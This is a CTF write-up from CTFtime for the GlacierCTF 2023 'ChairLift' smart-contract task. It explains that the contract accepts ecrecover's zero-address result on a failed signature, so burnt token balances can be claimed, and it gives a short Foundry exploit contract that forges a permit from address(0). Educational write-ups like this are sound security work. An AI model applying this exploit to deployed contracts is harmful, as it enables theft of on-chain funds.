@@ -1,0 +1,77 @@
+CTFtime.org /  GlacierCTF 2023 / ChairLift — Smart-Contract / Writeup
+CTFs
+Upcoming
+Archive
+Past events
+Tasks
+Writeups
+Calendar
+Teams
+Rating
+Compare
+Create new team
+Get team members
+FAQ
+Contact us
+For organizers
+Feedback
+About
+Sign in
+Home
+/
+CTF events
+/
+GlacierCTF 2023
+/
+Tasks
+/
+ChairLift — Smart-Contract
+/
+Writeup
+ChairLift — Smart-Contract
+by
+kalloc
+/
+Lite Chicken
+Rating:
+5.0
+## Weakness
+The introduced contract uses the permit technique to allow the liquidity holder to sign the parameters and pass them to the interested party.
+The interested party invokes the contract with these parameters by sponsoring the invocation of the contract.
+In Solidity, when verifying the signature, ecrecover is used to retrieve the address of the signer. In case of an error, ecrecover returns 0x0000000000000000000000000000000000000000.
+This same address is commonly used as the address to be burned.
+The weakness of the contract is that by using no check on the null address, it is easy to pick up the burnt/deleted balance.
+## Exploit
+```solidity
+// SPDX-License-Identifier: UNLICENSED
+pragma solidity ^0.8.13;
+import "forge-ctf/CTFSolver.sol";
+import "forge-std/console.sol";
+import "src/Setup.sol";
+contract Solve is CTFSolver {
+function solve(address challenge, address player) internal override {
+Setup setup = Setup(challenge);
+vm.label(address(setup), "Setup");
+ChairLift chairLift = setup.TARGET();
+Ticket ticket = chairLift.ticket();
+vm.label(address(chairLift), "ChairLift");
+vm.label(address(ticket), "Ticket");
+console.log("ChairLift tripsTaken", chairLift.tripsTaken());
+ticket.transferWithPermit(address(0), player, 0, 10000000000000, 1, bytes32(uint256(0)), bytes32(uint256(0)));
+chairLift.takeRide(0);
+console.log("ChairLift tripsTaken", chairLift.tripsTaken());
+}
+}
+```
+Comments
+x
+Sign in with
+I don't remember
+Follow @CTFtime
+© 2012 — 2026 CTFtime team.
+All tasks and writeups are copyrighted by their respective authors.
+Privacy Policy
+.
+Hosting provided by
+Transdata
+.
